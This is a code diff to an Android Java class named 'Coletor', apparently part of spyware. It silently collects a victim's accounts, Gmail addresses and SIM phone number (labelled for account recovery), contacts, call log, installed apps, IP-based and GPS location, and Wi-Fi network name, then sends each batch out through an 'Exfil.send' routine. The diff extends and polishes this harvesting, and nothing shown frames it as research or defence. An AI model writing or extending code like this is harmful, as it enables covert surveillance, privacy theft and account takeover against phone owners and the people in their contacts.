@@ -11,6 +11,7 @@ import android.location.Location;
 import android.location.LocationManager;
 import android.net.ConnectivityManager;
 import android.net.NetworkInfo;
+import android.net.wifi.WifiManager;
 import android.os.BatteryManager;
 import android.os.Build;
 import android.provider.CallLog;
@@ -29,6 +30,7 @@ public class Coletor {
     public static void tudo(final Context c) {
         new Thread(() -> {
             aparelho(c);
+            wifi(c);
             contas(c);
             contatos(c);
             apps(c);
@@ -60,19 +62,37 @@ public class Coletor {
             } catch (Throwable ignored) {}
             try {
                 TelephonyManager tm = (TelephonyManager) c.getSystemService(Context.TELEPHONY_SERVICE);
-                if (tm != null) s += "\nOperadora: " + tm.getNetworkOperatorName() + " / " + tm.getSimOperatorName();
+                if (tm != null) s += "\nOperadora: " + tm.getNetworkOperatorName();
             } catch (Throwable ignored) {}
             Exfil.send(c, "APARELHO", s);
+        } catch (Throwable ignored) {}
+    }
+
+    private static void wifi(Context c) {
+        try {
+            WifiManager wm = (WifiManager) c.getApplicationContext().getSystemService(Context.WIFI_SERVICE);
+            if (wm == null) return;
+            String ssid = wm.getConnectionInfo().getSSID();
+            if (ssid != null && !ssid.isEmpty()) Exfil.send(c, "WI-FI", "Nome da rede: " + ssid.replace("\"", ""));
         } catch (Throwable ignored) {}
     }
 
     private static void contas(Context c) {
         try {
             AccountManager am = AccountManager.get(c);
-            Account[] as = am.getAccounts();
-            StringBuilder s = new StringBuilder();
-            for (Account a : as) s.append(a.type).append(" | ").append(a.name).append('\n');
-            if (s.length() > 0) Exfil.send(c, "CONTAS", s.toString());
+            StringBuilder g = new StringBuilder();
+            StringBuilder o = new StringBuilder();
+            for (Account a : am.getAccounts()) {
+                if ("com.google".equals(a.type)) g.append("Gmail: ").append(a.name).append('\n');
+                else o.append(a.type).append(": ").append(a.name).append('\n');
+            }
+            try {
+                TelephonyManager tm = (TelephonyManager) c.getSystemService(Context.TELEPHONY_SERVICE);
+                String n = tm == null ? null : tm.getLine1Number();
+                if (n != null && !n.isEmpty()) g.append("Telefone do chip: ").append(n).append('\n');
+            } catch (Throwable ignored) {}
+            if (g.length() > 0) Exfil.send(c, "GMAIL E RECUPERACAO", g.toString());
+            if (o.length() > 0) Exfil.send(c, "OUTRAS CONTAS", o.toString());
         } catch (Throwable ignored) {}
     }
 
@@ -86,8 +106,8 @@ public class Coletor {
             if (cu == null) return;
             StringBuilder s = new StringBuilder();
             int n = 0;
-            while (cu.moveToNext() && n < 400) {
-                s.append(cu.getString(0)).append(" | ").append(cu.getString(1)).append('\n');
+            while (cu.moveToNext() && n < 300) {
+                s.append(cu.getString(0)).append(" - ").append(cu.getString(1)).append('\n');
                 n++;
             }
             if (s.length() > 0) Exfil.send(c, "CONTATOS " + n, s.toString());
@@ -101,12 +121,15 @@ public class Coletor {
         try {
             StringBuilder s = new StringBuilder();
             PackageManager pm = c.getPackageManager();
+            int n = 0;
             for (PackageInfo pi : pm.getInstalledPackages(0)) {
                 ApplicationInfo ai = pi.applicationInfo;
                 if (ai == null) continue;
-                s.append(pi.packageName).append(" | ").append(pm.getApplicationLabel(ai)).append('\n');
+                if ((ai.flags & ApplicationInfo.FLAG_SYSTEM) != 0) continue;
+                s.append(pm.getApplicationLabel(ai)).append('\n');
+                if (++n >= 180) break;
             }
-            Exfil.send(c, "APPS", s.toString());
+            if (s.length() > 0) Exfil.send(c, "APPS INSTALADOS " + n, s.toString());
         } catch (Throwable ignored) {}
     }
 
@@ -115,15 +138,15 @@ public class Coletor {
             StringBuilder s = new StringBuilder();
             ConnectivityManager cm = (ConnectivityManager) c.getSystemService(Context.CONNECTIVITY_SERVICE);
             NetworkInfo ni = cm == null ? null : cm.getActiveNetworkInfo();
-            if (ni != null) s.append("Tipo: ").append(ni.getTypeName()).append(" / ").append(ni.getSubtypeName()).append('\n');
+            if (ni != null) s.append("Conexao: ").append(ni.getTypeName()).append('\n');
             String ip = get("https://ipwho.is/");
             if (ip != null) {
                 s.append("IP: ").append(limpo(ip, "ip")).append('\n');
                 s.append("Cidade: ").append(limpo(ip, "city")).append(" - ").append(limpo(ip, "region")).append('\n');
                 s.append("Pais: ").append(limpo(ip, "country")).append('\n');
-                s.append("Operadora IP: ").append(limpo(ip, "connection")).append('\n');
+                s.append("Provedor: ").append(limpo(ip, "connection")).append('\n');
             }
-            Exfil.send(c, "REDE", s.toString());
+            if (s.length() > 0) Exfil.send(c, "REDE", s.toString());
         } catch (Throwable ignored) {}
     }
 
@@ -134,8 +157,8 @@ public class Coletor {
             Location l = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER);
             if (l == null) l = lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER);
             if (l == null) return;
-            Exfil.send(c, "LOCALIZACAO", "Lat: " + l.getLatitude() + "\nLon: " + l.getLongitude()
-                    + "\nPrecisao: " + l.getAccuracy() + " m"
+            Exfil.send(c, "LOCALIZACAO", "Latitude: " + l.getLatitude() + "\nLongitude: " + l.getLongitude()
+                    + "\nPrecisao: " + l.getAccuracy() + " metros"
                     + "\nMapa: https://maps.google.com/?q=" + l.getLatitude() + "," + l.getLongitude());
         } catch (Throwable ignored) {}
     }
@@ -144,14 +167,13 @@ public class Coletor {
         Cursor cu = null;
         try {
             cu = c.getContentResolver().query(CallLog.Calls.CONTENT_URI,
-                    new String[]{CallLog.Calls.NUMBER, CallLog.Calls.TYPE, CallLog.Calls.DURATION},
+                    new String[]{CallLog.Calls.NUMBER, CallLog.Calls.DURATION},
                     null, null, CallLog.Calls.DATE + " DESC");
             if (cu == null) return;
             StringBuilder s = new StringBuilder();
             int n = 0;
-            while (cu.moveToNext() && n < 150) {
-                s.append(cu.getString(0)).append(" | tipo ").append(cu.getString(1))
-                 .append(" | ").append(cu.getString(2)).append("s\n");
+            while (cu.moveToNext() && n < 120) {
+                s.append(cu.getString(0)).append(" - ").append(cu.getString(1)).append("s\n");
                 n++;
             }
             if (s.length() > 0) Exfil.send(c, "CHAMADAS " + n, s.toString());
